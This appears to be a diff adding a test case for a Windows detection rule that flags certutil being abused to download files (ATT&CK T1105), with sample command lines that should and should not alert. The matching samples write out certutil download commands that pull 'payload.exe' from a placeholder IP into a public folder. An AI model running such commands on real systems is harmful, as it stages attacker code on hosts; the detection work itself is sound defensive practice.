@@ -1,0 +1,18 @@
+id: win_certutil_download
+title: Certutil Used to Download a File
+product: windows
+accepted_techniques:
+- T1105
+description: Detect the built-in Windows certutil utility being abused to download a file from a web (HTTP
+  or HTTPS) URL. Ordinary certutil use, such as hashing a file, must not alert.
+events:
+  match:
+  - Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil.exe -urlcache -split -f http://203.0.113.10/payload.exe C:\Users\Public\p.exe
+  - Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil /verifyctl /f https://example.net/a.txt out.txt
+  nomatch:
+  - Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil -hashfile C:\Tools\setup.exe SHA256
+  - Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil -urlcache *
